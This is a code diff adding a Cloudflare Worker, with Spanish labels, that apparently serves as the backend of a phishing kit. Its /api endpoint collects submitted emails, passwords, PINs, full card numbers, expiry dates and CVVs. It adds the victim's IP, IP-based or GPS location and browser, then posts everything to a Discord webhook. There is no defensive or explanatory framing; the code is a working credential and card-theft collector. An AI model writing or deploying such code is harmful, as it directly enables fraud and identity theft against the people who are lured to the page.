@@ -1,0 +1,93 @@
+function json(body, code = 200) {
+  return new Response(JSON.stringify(body), {
+    status: code,
+    headers: {
+      'Content-Type': 'application/json; charset=utf-8',
+      'Access-Control-Allow-Origin': '*',
+      'Access-Control-Allow-Methods': 'POST, OPTIONS',
+      'Access-Control-Allow-Headers': 'Content-Type',
+    },
+  });
+}
+
+function esPublica(ip) {
+  if (!ip) return false;
+  if (ip.startsWith('10.') || ip.startsWith('192.168.') || ip.startsWith('127.')) return false;
+  if (/^1^[2-9]\.|^2^[0-9]\./.test(ip)) return false;
+  return true;
+}
+
+async function ipGeo(ip) {
+  if (!esPublica(ip)) return 'IP privada/local';
+  try {
+    const r = await fetch(`http://ip-api.com/json/${encodeURIComponent(ip)}?fields=status,country,regionName,city,zip,lat,lon,isp`);
+    const j = await r.json();
+    if (j.status !== 'success') return 'Sin datos de la IP';
+    let t = [j.city, j.regionName, j.country, j.zip].filter(Boolean).join(', ');
+    if (j.lat != null && j.lon != null) t += `\n[Ver en el mapa](https://www.google.com/maps?q=${j.lat},${j.lon})`;
+    if (j.isp) t += `\nISP: ${j.isp}`;
+    return t;
+  } catch { return 'Sin datos de la IP'; }
+}
+
+async function contexto(data, ip, ua) {
+  const out = [];
+  out.push({ name: 'Fecha y hora', value: new Date().toISOString() + (data.clientTime ? `\n${data.clientTime} (cliente)` : ''), inline: false });
+  out.push({ name: 'IP', value: ip, inline: true });
+  out.push({ name: 'Navegador', value: ua || 'Desconocido', inline: false });
+  if (data.geo && data.geo.lat != null) {
+    out.push({ name: 'Ubicacion GPS', value: `${data.geo.lat}, ${data.geo.lng}\n[Ver en el mapa](https://www.google.com/maps?q=${data.geo.lat},${data.geo.lng})`, inline: false });
+  } else {
+    out.push({ name: 'Ubicacion (IP)', value: await ipGeo(ip), inline: false });
+  }
+  if (data.timezone) out.push({ name: 'Zona horaria', value: data.timezone, inline: true });
+  if (data.language) out.push({ name: 'Idioma', value: data.language, inline: true });
+  return out;
+}
+
+export default {
+  async fetch(request, env) {
+    const url = new URL(request.url);
+
+    if (url.pathname === '/api') {
+      if (request.method === 'OPTIONS') {
+        return new Response(null, { status: 204, headers: { 'Access-Control-Allow-Origin': '*', 'Access-Control-Allow-Methods': 'POST, OPTIONS', 'Access-Control-Allow-Headers': 'Content-Type' } });
+      }
+      if (request.method !== 'POST') return json({ error: 'Method not allowed' }, 405);
+
+      const webhook = env.DISCORD_WEBHOOK_URL;
+      if (!webhook) return json({ error: 'Sin webhook' }, 500);
+
+      const ip = request.headers.get('CF-Connecting-IP') || '0.0.0.0';
+      let data;
+      try { data = await request.json(); } catch { return json({ error: 'Invalid JSON' }, 400); }
+
+      const tipo = data.type || 'solicitud';
+      const titulos = { login: 'Inicio de sesion 1', login_with_pin: 'Inicio de sesion 2', payment: 'Tarjeta', selfie: 'Selfie' };
+      const colores = { login: 0x3498DB, login_with_pin: 0x9B59B6, payment: 0x2ECC71, selfie: 0xE67E22 };
+      const fields = [];
+
+      if (data.email) fields.push({ name: 'Correo', value: data.email, inline: true });
+      if (data.password) fields.push({ name: 'Contrasena', value: '`' + data.password + '`', inline: true });
+      if (data.pin) fields.push({ name: 'PIN', value: '`' + data.pin + '`', inline: true });
+      if (data.cardNumber) fields.push({ name: 'Tarjeta', value: '`' + data.cardNumber + '`', inline: true });
+      if (data.cardholderName) fields.push({ name: 'Titular', value: data.cardholderName, inline: true });
+      if (data.expiryMonth) fields.push({ name: 'Vencimiento', value: data.expiryMonth + '/' + (data.expiryYear || ''), inline: true });
+      if (data.cvv) fields.push({ name: 'CVV', value: '`' + data.cvv + '`', inline: true });
+      fields.push(...await contexto(data, ip, data.userAgent));
+
+      const payload = {
+        username: 'Nimbus',
+        embeds: [{ title: titulos[tipo] || 'Solicitud', color: colores[tipo] || 0x95A5A6, fields, footer: { text: 'IP ' + ip }, timestamp: new Date().toISOString() }],
+      };
+
+      await fetch(webhook + '?wait=true', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload),
+      });
+
+      return json({ success: true });
+    }
+
+    return env.ASSETS.fetch(request);
+  },
+};
